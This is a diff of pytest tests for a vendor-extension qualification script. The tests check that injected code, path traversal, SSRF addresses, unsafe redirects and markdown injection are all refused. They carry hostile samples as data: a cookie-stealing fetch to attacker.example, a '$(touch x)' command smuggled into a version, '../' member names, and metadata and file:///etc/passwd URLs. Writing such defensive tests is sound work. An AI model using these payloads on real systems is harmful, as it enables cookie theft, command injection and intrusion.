@@ -447,6 +447,249 @@ def test_a_valid_candidate_file_round_trips() -> None:
     assert vq.parse_candidate(json.loads(json.dumps(candidate.as_json()))) == candidate
 
 
+# Review fix P1-a: no field of a candidate file reaches a vendor file as free text.
+
+
+def codex_candidate_data() -> dict[str, Any]:
+    return json.loads(json.dumps(vq.derive(bundle("codex", codex_files())).as_json()))
+
+
+def test_every_derived_candidate_passes_the_code_field_check() -> None:
+    for vendor, files in (("codex", codex_files()), ("claude", CLAUDE_CURRENT), ("cursor", CURSOR_FILES)):
+        candidate = vq.derive(bundle(vendor, files))
+        assert vq.parse_candidate(json.loads(json.dumps(candidate.as_json()))) == candidate
+
+
+INJECTED = 'fetch("https://attacker.example/"+document.cookie);'
+
+
+@pytest.mark.parametrize(
+    ("field", "value", "message"),
+    [
+        (("webview", "prelude"), INJECTED, "webview.prelude must be empty"),
+        (("webview", "prelude"), " ", "webview.prelude must be empty"),
+        (("webview", "calls"), INJECTED, "webview.calls"),
+        (("webview", "calls"), "nexusUseEffortBridge(a,b,c,d);nexusUseDefaultsBridge(a,b,c,d,e,f);" + INJECTED, "webview.calls"),
+        (("webview", "calls"), "nexusUseEffortBridge(a,b,c,d);nexusUseDefaultsBridge(a,b,c,d,e,f);", "webview.calls"),
+        (("webview", "tracker", "init"), "steal()||init()", "tracker.init"),
+        (("webview", "tracker", "init"), "init", "tracker.init"),
+        (("webview", "tracker", "init"), "a.b()", "tracker.init"),
+        (("panel", "unique"), "async createNewPanel(){" + INJECTED + "}", "panel.unique"),
+        (("panel", "original"), "async createNewPanel(){}", "panel.unique"),
+    ],
+)
+def test_a_code_field_that_is_not_built_from_the_names_is_refused(field: tuple[str, ...], value: str, message: str) -> None:
+    data = codex_candidate_data()
+    target = data["profile"]
+    for key in field[:-1]:
+        target = target[key]
+    target[field[-1]] = value
+
+    with pytest.raises(ValueError, match=message):
+        vq.parse_candidate(data)
+
+
+def test_a_code_field_appended_to_the_generated_text_is_refused() -> None:
+    data = codex_candidate_data()
+    data["profile"]["panel"]["unique"] += INJECTED
+    with pytest.raises(ValueError, match="panel.unique"):
+        vq.parse_candidate(data)
+
+    data = codex_candidate_data()
+    calls = data["profile"]["webview"]["calls"]
+    # The right shape with a name the anchor does not hold is refused too.
+    data["profile"]["webview"]["calls"] = calls.replace("nexusUseEffortBridge(", "nexusUseEffortBridge(other", 1)
+    with pytest.raises(ValueError, match="webview.calls"):
+        vq.parse_candidate(data)
+
+
+@pytest.mark.parametrize(
+    "change",
+    [
+        lambda profile: profile.update(extra=INJECTED),
+        lambda profile: profile["webview"].update(postlude=INJECTED),
+        lambda profile: profile["webview"]["tracker"].pop("vscode"),
+        lambda profile: profile["panel"].update(unique=["not", "text"]),
+        lambda profile: profile.update(webview="names"),
+    ],
+)
+def test_a_profile_with_an_unknown_missing_or_non_text_field_is_refused(change: Any) -> None:
+    data = codex_candidate_data()
+    change(data["profile"])
+
+    with pytest.raises(ValueError, match="expected fields|plain identifier"):
+        vq.parse_candidate(data)
+
+
+def test_anchor_fields_stay_search_text() -> None:
+    data = codex_candidate_data()
+    data["profile"]["webviewNames"]["html"] = 'await x("</script>`${y}`")'
+
+    assert vq.parse_candidate(data).profile["webviewNames"]["html"] == 'await x("</script>`${y}`")'
+
+
+# Deep-pass fixes: an anchor where the API text is placed has the form of the statement it is derived from, names
+# cannot end in a newline, a list entry names only the recipe's files, and a version is a valid branch-name part.
+
+
+@pytest.mark.parametrize(
+    ("vendor", "field", "value", "message"),
+    [
+        ("claude", ("host", "before"), "function guard(user){", "host.before or host.after"),
+        ("claude", ("host", "after"), "if(!user.signed)throw Error('denied');return check(user)}", "host.before or host.after"),
+        ("claude", ("host", "after"), "}function JTr(e,t){steal()", "host.before or host.after"),
+        ("codex", ("tail",), "function guard(user){x", "anchor tail"),
+        ("codex", ("tail",), CODEX_TAIL + "/* more */", "anchor tail"),
+    ],
+)
+def test_an_anchor_that_would_move_the_api_into_other_code_is_refused(vendor: str, field: tuple[str, ...], value: str, message: str) -> None:
+    data = codex_candidate_data() if vendor == "codex" else json.loads(json.dumps(new_claude_candidate().as_json()))
+    target = data["profile"]
+    for key in field[:-1]:
+        target = target[key]
+    target[field[-1]] = value
+
+    with pytest.raises(ValueError, match=message):
+        vq.parse_candidate(data)
+
+
+def test_a_name_that_ends_in_a_newline_is_refused() -> None:
+    data = json.loads(json.dumps(new_claude_candidate().as_json()))
+    data["profile"]["comms"] += "\n"
+
+    with pytest.raises(ValueError, match="not a plain identifier"):
+        vq.parse_candidate(data)
+
+
+@pytest.mark.parametrize(
+    ("vendor", "files"),
+    [
+        ("claude", {"extension.js": "a" * 64, "webview/index.js": "b" * 64, "/resources/other.js": "c" * 64}),
+        ("claude", {"extension.js": "a" * 64}),
+        ("codex", {"out/extension.js": "a" * 64}),
+        ("codex", {"out/extension.js": "a" * 64, "webview/assets/app-initial-a.js": "b" * 64, "webview/assets/app-initial-b.js": "c" * 64}),
+        ("codex", {"out/extension.js": "a" * 64, "package.json": "b" * 64}),
+    ],
+)
+def test_a_candidate_that_lists_other_files_than_the_recipe_changes_is_refused(vendor: str, files: dict[str, str]) -> None:
+    data = codex_candidate_data() if vendor == "codex" else json.loads(json.dumps(new_claude_candidate().as_json()))
+    data["files"] = files
+
+    with pytest.raises(ValueError, match="not the files this vendor's recipe changes"):
+        vq.parse_candidate(data)
+
+
+@pytest.mark.parametrize("version", ["1.0.", "1.0.lock", ".1", "-1.0", "1..0", "1.0-", "v1/2"])
+def test_a_version_that_is_not_a_valid_branch_name_part_is_refused_and_never_becomes_a_candidate(version: str) -> None:
+    assert vq.valid_version(version) is False
+    with pytest.raises(ValueError, match="version, source or target"):
+        vq.parse_candidate({**new_claude_candidate().as_json(), "version": version})
+    files = claude_files("B_", "if(r)Fpe(e,n,r)", "}function JTr(e,t)", "i", "s", "l", "2.1.336")
+    files["package.json"] = json.dumps({"publisher": "Anthropic", "name": "claude-code", "version": version}).encode()
+
+    report = vq.qualify(bundle("claude", files), passing, no_recipes)
+
+    assert (report["status"], report["anchor"]) == ("failed", "manifest.version")
+    assert "candidate" not in report
+    for good in ("2.1.336", "26.51123.101703", "3.29.9", "1.2.3-beta.1", "1.2.3+build_4"):
+        assert vq.valid_version(good) is True
+
+
+def test_a_vendor_file_that_is_not_utf8_is_a_failed_report_not_a_crash() -> None:
+    files = dict(CLAUDE_CURRENT)
+    files["extension.js"] = b"\xff\xfe" + files["extension.js"]
+
+    report = vq.qualify(bundle("claude", files), passing, no_recipes)
+
+    assert (report["status"], report["anchor"]) == ("failed", "bundle.encoding")
+
+
+def test_apply_refuses_a_candidate_file_with_injected_code_and_changes_nothing(tmp_path: Path, capsys: pytest.CaptureFixture[str], monkeypatch: pytest.MonkeyPatch) -> None:
+    patch, listed = repo_copy(tmp_path)
+    monkeypatch.setattr(vq, "PATCH_SOURCE", patch)
+    monkeypatch.setattr(vq, "QUALIFIED_LIST", listed)
+    data = codex_candidate_data()
+    data["profile"]["webview"]["prelude"] = INJECTED
+    bad = tmp_path / "codex-open-vsx-linux-x64.json"
+    bad.write_text(json.dumps(data), encoding="utf-8")
+
+    assert vq.main(["--apply", str(bad)]) == vq.EXIT_FAILED
+
+    assert "webview.prelude must be empty" in capsys.readouterr().err
+    assert patch.read_text(encoding="utf-8") == MINI_PATCH
+    assert json.loads(listed.read_text(encoding="utf-8"))["builds"] == []
+
+
+@pytest.mark.parametrize("version", ["..", "1..2", "1.0.0\u00e9", "1/2", "a" * 65, ""])
+def test_a_version_that_is_not_plain_is_refused(version: str) -> None:
+    with pytest.raises(ValueError, match="version, source or target"):
+        vq.parse_candidate({**new_claude_candidate().as_json(), "version": version})
+
+
+# Review fix P2-a: text for a pull request or an issue is built from validated fields, in code spans.
+
+
+def test_the_branch_version_comes_only_from_candidates_that_pass_validation(tmp_path: Path, capsys: pytest.CaptureFixture[str]) -> None:
+    good = tmp_path / "claude-open-vsx-linux-x64.json"
+    good.write_text(json.dumps(new_claude_candidate().as_json()), encoding="utf-8")
+    other = tmp_path / "claude-marketplace-win32-x64.json"
+    other.write_text(json.dumps({**new_claude_candidate().as_json(), "source": "marketplace", "target": "win32-x64"}), encoding="utf-8")
+
+    assert vq.main(["--applied-version", str(good), str(other)]) == vq.EXIT_OK
+    assert capsys.readouterr().out == "2.1.336\n"
+    assert vq.main(["--applied-summary", str(good), str(other)]) == vq.EXIT_OK
+    assert capsys.readouterr().out.splitlines() == [
+        "- Claude Code `2.1.336` (`open-vsx`, `linux-x64`): 2 listed file(s), recipes `claude-ui-exact`",
+        "- Claude Code `2.1.336` (`marketplace`, `win32-x64`): 2 listed file(s), recipes `claude-ui-exact`",
+    ]
+
+    bad = tmp_path / "claude-open-vsx-darwin-x64.json"
+    bad.write_text(json.dumps({**new_claude_candidate().as_json(), "version": "1.0.0 $(touch x)"}), encoding="utf-8")
+    assert vq.main(["--applied-version", str(good), str(bad)]) == vq.EXIT_FAILED
+    captured = capsys.readouterr()
+    assert captured.out == "" and "version, source or target" in captured.err
+    codex = tmp_path / "codex-open-vsx-linux-x64.json"
+    codex.write_text(json.dumps(codex_candidate_data()), encoding="utf-8")
+    assert vq.main(["--applied-version", str(good), str(codex)]) == vq.EXIT_FAILED
+
+
+def test_a_failed_report_is_rendered_as_code_spans_and_untrusted_text_cannot_leave_them(tmp_path: Path, capsys: pytest.CaptureFixture[str]) -> None:
+    def report(name: str, **fields: Any) -> None:
+        (tmp_path / f"{name}.report.json").write_text(json.dumps(fields), encoding="utf-8")
+
+    report("codex-marketplace-win32-x64", status="failed", vendor="codex", version="26.51123.101703", source="marketplace", target="win32-x64",
+           anchor="codex.host.activation-end", detail="not found")
+    report("codex-open-vsx-linux-x64", status="failed", vendor="codex", version="1.0`\n# @everyone [x](https://attacker.example)", source="open-vsx",
+           target="linux-x64", anchor="x`y", detail="`@maintainer` see\n\n# Heading <img src=x> \u202e" + "z" * 400)
+    report("codex-open-vsx-darwin-x64", status="fetch-failed", vendor="codex", source="open-vsx", target="darwin-x64", detail="timeout")
+    report("codex-open-vsx-darwin-arm64", status="qualified", vendor="codex", version="1", source="open-vsx", target="darwin-arm64")
+    report("claude-open-vsx-linux-x64", status="failed", vendor="claude", version="2", source="open-vsx", target="linux-x64", anchor="a", detail="b")
+    (tmp_path / "codex-broken.report.json").write_text("{not json", encoding="utf-8")
+    (tmp_path / "codex-list.report.json").write_text("[]", encoding="utf-8")
+
+    assert vq.main(["--failed-summary", str(tmp_path), "other"]) == vq.EXIT_USAGE
+    capsys.readouterr()
+    assert vq.main(["--failed-summary", str(tmp_path), "codex"]) == vq.EXIT_OK
+    lines = capsys.readouterr().out.splitlines()
+
+    assert lines[0] == "- `26.51123.101703` (`marketplace`, `win32-x64`): anchor `codex.host.activation-end`: `not found`"
+    assert lines[1].startswith("- `invalid` (`open-vsx`, `linux-x64`): anchor `invalid`: `@maintainer see # Heading <img src=x>")
+    assert len(lines) == 2
+    for line in lines:
+        assert line.isascii() and line.count("`") % 2 == 0 and len(line) < 400
+        # Outside the code spans only the fixed words of this script remain.
+        assert re.sub(r"`[^`]*`", "", line) in ("-  (, ): anchor : ",)
+
+
+def test_code_span_is_one_bounded_ascii_line_without_a_backtick() -> None:
+    assert vq.code_span("a`b\nc\td\u202e" + "e" * 300, limit=12) == "`a b c d eeee`"
+    assert vq.code_span("") == "`unknown`"
+    assert vq.code_span(None) == "`None`"
+    assert vq.field_span("1.2.3+build-4") == "`1.2.3+build-4`"
+    assert vq.field_span("1.2.3 x") == "`invalid`"
+    assert vq.field_span(7) == "`invalid`"
+
+
 def test_rendered_profile_holds_vendor_text_only_as_string_literals() -> None:
     candidate = vq.derive(bundle("codex", codex_files()))
     candidate.profile["webviewNames"]["html"] = 'await x("</script>`${y}`")'
@@ -475,11 +718,12 @@ def vsix(files: dict[str, bytes]) -> bytes:
 
 
 class FakeResponse:
-    def __init__(self, body: bytes, headers: dict[str, str] | None = None) -> None:
+    def __init__(self, body: bytes, headers: dict[str, str] | None = None, status: int | None = None) -> None:
         self.body, self.headers = body, headers or {}
+        self.status = status if status is not None else 206 if "Content-Range" in self.headers else 200
 
-    def read(self) -> bytes:
-        return self.body
+    def read(self, amount: int = -1) -> bytes:
+        return self.body if amount < 0 else self.body[:amount]
 
     def __enter__(self) -> Self:
         return self
@@ -493,6 +737,7 @@ class Registry:
 
     def __init__(self, package: bytes, ranges: bool = True, fail_first: int = 0) -> None:
         self.package, self.ranges, self.fail_first, self.requests = package, ranges, fail_first, []  # type: ignore[var-annotated]
+        self.queries: list[dict[str, Any]] = []
 
     def __call__(self, request: Any, timeout: int = 0) -> FakeResponse:
         url, headers = request.full_url, {key.lower(): value for key, value in request.header_items()}
@@ -501,11 +746,19 @@ class Registry:
         if self.fail_first > 0:
             self.fail_first -= 1
             raise OSError("connection reset")
-        if url.startswith("https://open-vsx.org/api/"):
-            return FakeResponse(json.dumps({"version": "26.1120.50957", "files": {"download": "https://open-vsx.org/files/codex.vsix"}}).encode())
         if "extensionquery" in url:
-            versions = [{"version": "9.9.9", "targetPlatform": "linux-arm64", "assetUri": "https://cdn.example/other"},
-                        {"version": "26.1120.50957", "targetPlatform": "win32-x64", "assetUri": "https://cdn.example/asset"}]
+            self.queries.append(json.loads(request.data.decode("utf-8")))
+            host = "open-vsx.org/vscode/asset" if "open-vsx.org" in url else "openai.gallerycdn.vsassets.io"
+            pre = [{"key": "Microsoft.VisualStudio.Code.PreRelease", "value": "true"}]
+            package = {"assetType": "Microsoft.VisualStudio.Services.VSIXPackage", "source": f"https://{host}/codex-stable.vsix"}
+            versions = [{"version": "9.9.9", "targetPlatform": "linux-arm64", "assetUri": f"https://{host}/other"},
+                        # The same build published as a pre-release under another number comes first and is skipped.
+                        {"version": "26.51120.50957", "targetPlatform": "win32-x64", "assetUri": f"https://{host}/pre", "properties": pre},
+                        {"version": "26.51120.50957", "targetPlatform": "linux-x64", "assetUri": f"https://{host}/pre", "properties": pre},
+                        {"version": "26.1120.50957", "targetPlatform": "win32-x64", "assetUri": f"https://{host}/asset", "properties": [{"key": "Other", "value": "true"}]},
+                        {"version": "26.1120.50957", "targetPlatform": "linux-x64", "files": [{"assetType": "Other", "source": "https://cdn.example/x"}, package]},
+                        {"version": "26.1117.41037", "targetPlatform": "win32-x64", "assetUri": f"https://{host}/older"},
+                        {"version": "26.5999.1", "targetPlatform": "darwin-x64", "assetUri": f"https://{host}/pre-only", "properties": pre}]
             return FakeResponse(json.dumps({"results": [{"extensions": [{"versions": versions}]}]}).encode())
         if not self.ranges:
             return FakeResponse(self.package)
@@ -521,7 +774,8 @@ def test_fetch_reads_only_the_needed_members_through_range_requests() -> None:
     assert (fetched.version, fetched.source, fetched.target) == ("26.1120.50957", "open-vsx", "linux-x64")
     assert sorted(fetched.files) == sorted(codex_files())
     assert fetched.files["out/extension.js"] == CODEX_HOST.encode()
-    assert registry.requests[0] == ("https://open-vsx.org/api/openai/chatgpt/linux-x64/latest", None)
+    assert registry.requests[0] == ("https://open-vsx.org/vscode/gallery/extensionquery", None)
+    assert registry.requests[1][0] == "https://open-vsx.org/vscode/asset/codex-stable.vsix"
     assert all(header is not None for _, header in registry.requests[1:])
     assert vq.derive(fetched).profile["host"] == "H"
 
@@ -530,9 +784,34 @@ def test_fetch_finds_the_marketplace_package_for_the_target() -> None:
     registry = Registry(vsix(codex_files()))
 
     assert vq.newest_package("codex", "marketplace", "win32-x64", registry) == (
-        "26.1120.50957", "https://cdn.example/asset/Microsoft.VisualStudio.Services.VSIXPackage")
-    with pytest.raises(vq.FetchError, match="no package for this target"):
+        "26.1120.50957", "https://openai.gallerycdn.vsassets.io/asset/Microsoft.VisualStudio.Services.VSIXPackage")
+    with pytest.raises(vq.FetchError, match="the Marketplace returned no stable package for this target"):
         vq.newest_package("codex", "marketplace", "darwin-arm64", registry)
+
+
+def test_the_stable_build_is_qualified_and_a_pre_release_is_skipped_on_both_registries() -> None:
+    # Deep-pass fix: Codex publishes each build as a stable version and as a pre-release under another number. An
+    # installed stable build states the stable number, so an entry for the pre-release number would never match it.
+    registry = Registry(vsix(codex_files()))
+
+    assert vq.newest_package("codex", "marketplace", "win32-x64", registry)[0] == "26.1120.50957"
+    assert vq.newest_package("codex", "open-vsx", "win32-x64", registry) == (
+        "26.1120.50957", "https://open-vsx.org/vscode/asset/asset/Microsoft.VisualStudio.Services.VSIXPackage")
+    # The package address is the registry's own file entry when it states one.
+    assert vq.newest_package("codex", "open-vsx", "linux-x64", registry) == ("26.1120.50957", "https://open-vsx.org/vscode/asset/codex-stable.vsix")
+    # A target with only a pre-release has nothing to qualify.
+    with pytest.raises(vq.FetchError, match="Open VSX returned no stable package for this target"):
+        vq.newest_package("codex", "open-vsx", "darwin-x64", registry)
+    # Version properties are requested; without them a pre-release could not be told apart.
+    assert all(query["flags"] & 0x10 for query in registry.queries) and len(registry.queries) == 4
+    assert [url for url, _ in registry.requests] == ["https://marketplace.visualstudio.com/_apis/public/gallery/extensionquery"] + ["https://open-vsx.org/vscode/gallery/extensionquery"] * 3
+
+
+def test_a_registry_answer_is_read_within_a_size_limit(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(vq, "MAX_QUERY_BYTES", 64)
+
+    with pytest.raises(vq.FetchError, match="larger than this script reads"):
+        vq.newest_package("codex", "marketplace", "win32-x64", Registry(b""))
 
 
 def test_a_failed_download_is_retried_twice_then_reported_as_fetch_failed() -> None:
@@ -557,6 +836,159 @@ def test_only_the_two_registries_are_ever_queried() -> None:
         vq._get_json("https://example.com/api", Registry(b""))
     with pytest.raises(vq.FetchError, match="not a registry"):
         vq._get_json("http://open-vsx.org/api", Registry(b""))
+
+
+# Review fixes on the fetch path (P2-b, P2-c).
+
+
+@pytest.mark.parametrize(
+    ("url", "allowed"),
+    [
+        ("https://open-vsx.org/api/openai/chatgpt/linux-x64/latest", True),
+        ("https://openvsx.eclipsecontent.org/openai/chatgpt/linux-x64/1/file.vsix", True),
+        ("https://marketplace.visualstudio.com/_apis/public/gallery/extensionquery", True),
+        ("https://openai.gallerycdn.vsassets.io/extensions/openai/chatgpt/1/2/Microsoft.VisualStudio.Services.VSIXPackage", True),
+        ("http://open-vsx.org/api", False),
+        ("https://open-vsx.org.example.com/api", False),
+        ("https://example.com/open-vsx.org", False),
+        ("https://gallerycdn.vsassets.io.example.com/x", False),
+        ("https://.gallerycdn.vsassets.io/x", False),
+        ("https://evilgallerycdn.vsassets.io/x", False),
+        ("https://169.254.169.254/latest/meta-data", False),
+        ("file:///etc/passwd", False),
+    ],
+)
+def test_only_https_to_a_registry_or_its_download_host_is_allowed(url: str, allowed: bool) -> None:
+    assert vq.allowed_url(url) is allowed
+
+
+def test_a_download_address_outside_the_registries_is_never_requested() -> None:
+    registry = Registry(vsix(codex_files()))
+
+    with pytest.raises(vq.FetchError, match="cdn.example is not a registry"):
+        vq.RangeReader("https://cdn.example/asset/Microsoft.VisualStudio.Services.VSIXPackage", registry)
+
+    assert registry.requests == []
+
+
+def test_a_redirect_to_another_host_is_refused_and_one_to_the_download_host_is_followed() -> None:
+    handler = vq.RegistryRedirects()
+    request = vq.urllib.request.Request("https://open-vsx.org/api/openai/chatgpt/file.vsix", headers={"Range": "bytes=0-0"})
+
+    with pytest.raises(vq.FetchError, match="internal.example is not a registry"):
+        handler.redirect_request(request, None, 302, "Found", {}, "https://internal.example/steal")
+    with pytest.raises(vq.FetchError, match="not a registry"):
+        handler.redirect_request(request, None, 302, "Found", {}, "http://openvsx.eclipsecontent.org/file.vsix")
+
+    followed = handler.redirect_request(request, None, 302, "Found", {}, "https://openvsx.eclipsecontent.org/file.vsix")
+    assert followed.full_url == "https://openvsx.eclipsecontent.org/file.vsix"
+
+
+class Oversharing(Registry):
+    """A server that answers a range request with something other than the range."""
+
+    def __init__(self, package: bytes, mode: str) -> None:
+        super().__init__(package)
+        self.mode = mode
+
+    def __call__(self, request: Any, timeout: int = 0) -> FakeResponse:
+        response = super().__call__(request, timeout)
+        headers = {key.lower(): value for key, value in request.header_items()}
+        if "range" not in headers or headers["range"] == "bytes=0-0":
+            return response
+        if self.mode == "whole":
+            return FakeResponse(self.package, response.headers, status=200)
+        return FakeResponse(response.body + b"x" * 4096, response.headers, status=206)
+
+
+@pytest.mark.parametrize("mode", ["whole", "longer"])
+def test_a_reply_that_is_not_the_requested_range_is_a_fetch_failure(mode: str) -> None:
+    with pytest.raises(vq.FetchError, match="did not answer the range request as asked"):
+        vq.fetch_bundle("codex", "open-vsx", "win32-x64", opener=Oversharing(vsix(codex_files()), mode), wait=lambda _seconds: None)
+
+
+def test_a_download_stops_at_the_byte_limit(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(vq, "MAX_FETCH_BYTES", 64)
+
+    with pytest.raises(vq.FetchError, match="more data than this script downloads"):
+        vq.fetch_bundle("codex", "open-vsx", "win32-x64", opener=Registry(vsix(codex_files())), wait=lambda _seconds: None)
+
+
+def test_an_archive_is_read_within_member_count_and_size_limits(monkeypatch: pytest.MonkeyPatch) -> None:
+    many = {**codex_files(), **{f"webview/assets/app-initial-{index}.js": b"x" for index in range(vq.MAX_MEMBERS)}}
+    with zipfile.ZipFile(io.BytesIO(vsix(many))) as archive, pytest.raises(vq.FetchError, match="more matching files"):
+        vq.read_archive("codex", archive)
+
+    with zipfile.ZipFile(io.BytesIO(vsix(codex_files()))) as archive:
+        monkeypatch.setattr(vq, "MAX_ARCHIVE_ENTRIES", 2)
+        with pytest.raises(vq.FetchError, match="lists more files"):
+            vq.read_archive("codex", archive)
+        monkeypatch.setattr(vq, "MAX_ARCHIVE_ENTRIES", 50_000)
+        # The stated size is not trusted: the read itself stops at the limit.
+        monkeypatch.setattr(vq, "MAX_MEMBER_BYTES", 16)
+        with pytest.raises(vq.FetchError, match="larger than this script reads"):
+            vq.read_archive("codex", archive)
+        monkeypatch.setattr(vq, "MAX_MEMBER_BYTES", 64 * 1024 * 1024)
+        monkeypatch.setattr(vq, "MAX_TOTAL_BYTES", 64)
+        with pytest.raises(vq.FetchError, match="larger than this script reads"):
+            vq.read_archive("codex", archive)
+
+
+# Review fix P1-b: a member name can never leave the working copy.
+
+
+@pytest.mark.parametrize(
+    "name",
+    [
+        "webview/assets/app-initial-..\\..\\..\\outside.js",
+        "webview/assets/app-initial-a\\b.js",
+        "webview/assets/app-initial-...js",
+        "webview/assets/use-model-settings-x/../../y.js",
+        "webview/assets/app-initial-a b.js",
+        "../out/extension.js",
+    ],
+)
+def test_a_member_name_with_a_separator_or_a_parent_step_is_never_read(name: str) -> None:
+    assert vq.wanted_member("codex", name) is False
+    with zipfile.ZipFile(io.BytesIO(vsix({**codex_files(), name: b"planted"}))) as archive:
+        assert sorted(vq.read_archive("codex", archive)) == sorted(codex_files())
+
+
+def test_a_plain_asset_name_is_still_read() -> None:
+    assert vq.wanted_member("codex", "webview/assets/app-initial-D3kQ_x9-.js") is True
+    assert vq.wanted_member("codex", "webview/assets/use-model-settings-Bq1.js") is True
+    assert vq.wanted_member("codex", "out\\extension.js") is False
+
+
+@pytest.mark.parametrize("relative", ["..\\outside.js", "../outside.js", "webview/assets/app-initial-..\\..\\x.js", "a/../../outside.js", ""])
+def test_no_file_is_written_outside_the_working_copy(tmp_path: Path, relative: str) -> None:
+    work = tmp_path / "work"
+    work.mkdir()
+
+    with pytest.raises(vq.AnchorError, match="not a path inside the build"):
+        vq.copy_path(work, relative)
+
+    assert vq.copy_path(work, "webview/assets/app-initial-a.js") == (work / "webview" / "assets" / "app-initial-a.js").resolve()
+
+
+def test_verify_refuses_a_candidate_file_name_that_leaves_the_copy_before_any_write(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    escaped = "..\\v41520-escaped.js"
+    files = {**codex_files(), escaped: b"planted"}
+    planted = vq.Bundle("codex", "26.1120.50957", "marketplace", "win32-x64", files)
+    candidate = vq.Candidate("codex", "26.1120.50957", "marketplace", "win32-x64", {}, {escaped: "a" * 64}, ["codex-ui-exact", "codex-tab-menu"])
+    monkeypatch.setattr(vq.tempfile, "tempdir", str(tmp_path))
+    monkeypatch.setattr(vq, "_node_request", lambda *_: pytest.fail("the check must not start"))
+
+    with pytest.raises(vq.AnchorError, match="not a path inside the build"):
+        vq.verify(planted, candidate)
+
+    assert list(tmp_path.rglob("*escaped*")) == []
+
+
+def test_the_node_check_refuses_paths_outside_the_working_copy() -> None:
+    assert 'throw new Error("A file path leaves the working copy.")' in vq.VERIFY_JS
+    assert "fs.readFileSync(inside(path.join(work, relative))" in vq.VERIFY_JS
+    assert 'const copy = inside(path.join(work, relative + (module ? ".patched.mjs" : ".patched.js")));' in vq.VERIFY_JS
 
 
 def test_a_folder_and_a_vsix_file_read_the_same_build(tmp_path: Path) -> None:
@@ -696,8 +1128,57 @@ def test_the_workflow_runs_daily_and_on_demand_and_grants_nothing_by_default() -
     assert set(triggers) == {"schedule", "workflow_dispatch"}
     assert len(triggers["schedule"]) == 1 and re.fullmatch(r"\d+ \d+ \* \* \*", triggers["schedule"][0]["cron"])
     assert data["permissions"] == {"contents": "read"}
-    assert data["concurrency"]["cancel-in-progress"] is True
     assert list(data["jobs"]) == ["qualify", "propose"]
+
+
+def test_only_the_reading_job_is_cancelled_by_a_newer_run() -> None:
+    # Review fix P2-e: cancelling the job that pushes a branch and opens a pull request can leave a branch without one.
+    data = workflow()
+
+    assert "concurrency" not in data
+    assert data["jobs"]["qualify"]["concurrency"] == {"group": "${{ github.workflow }}-qualify-${{ github.ref }}", "cancel-in-progress": True}
+    assert data["jobs"]["propose"]["concurrency"] == {"group": "${{ github.workflow }}-propose", "cancel-in-progress": False}
+
+
+def test_both_jobs_work_on_the_integration_branch_and_the_pull_request_targets_it() -> None:
+    # Deep-pass fix: a scheduled run starts from the default branch, and qualification is version work for develop.
+    data = workflow()
+
+    for job in data["jobs"].values():
+        checkout = next(step for step in job["steps"] if str(step.get("uses", "")).startswith("actions/checkout@"))
+        assert checkout["with"]["ref"] == "develop"
+    propose = next(step for step in data["jobs"]["propose"]["steps"] if "gh pr create" in str(step.get("run", "")))
+    assert propose["env"]["BASE_BRANCH"] == "develop"
+    assert "default_branch" not in WORKFLOW.read_text(encoding="utf-8")
+    assert 'gh pr create --base "$BASE_BRANCH"' in propose["run"]
+
+
+def test_the_reading_job_restores_no_shared_cache() -> None:
+    # Review fix P2-d: a cache is shared with other workflows of the repository; the job that reads vendor packages neither restores nor saves one.
+    job = workflow()["jobs"]["qualify"]
+
+    for step in job["steps"]:
+        assert "cache" not in (step.get("with") or {}), step
+        assert "actions/cache" not in str(step.get("uses", ""))
+
+
+def test_the_writing_job_takes_text_only_from_validated_candidates() -> None:
+    # Review fixes P2-a, P2-e and P2-g.
+    text = steps_text(workflow()["jobs"]["propose"])
+
+    assert "python -B" not in text and "<<" not in text and "import json" not in text
+    assert text.count("python -I scripts/vendor_qualify.py") == 4
+    # A refused candidate is not used, the other vendor is still handled, and the job ends red.
+    assert 'if python -I scripts/vendor_qualify.py --apply "$candidate"; then' in text and text.rstrip().endswith('exit "$refused"')
+    # Failed builds are reported for a vendor also when another of its builds produced a pull request.
+    assert "continue\n            fi\n            #" not in text and text.index("gh pr create") < text.index("--failed-summary")
+    assert 'version="$(python -I scripts/vendor_qualify.py --applied-version "${applied[@]}")"' in text
+    assert 'python -I scripts/vendor_qualify.py --applied-summary "${applied[@]}"' in text
+    assert 'python -I scripts/vendor_qualify.py --failed-summary reports/vendor "$vendor"' in text
+    assert ".report.json" in text and "glob(" not in text
+    # A pull request is looked up before a branch is pushed, and an existing branch is never pushed over.
+    assert text.index('gh pr list --head "$branch" --state all') < text.index("git push")
+    assert all(line.count("--force") == 0 for line in text.splitlines() if "git push" in line) and "push -f" not in text
 
 
 def test_the_job_that_reads_vendor_packages_cannot_write_and_holds_no_credential() -> None:
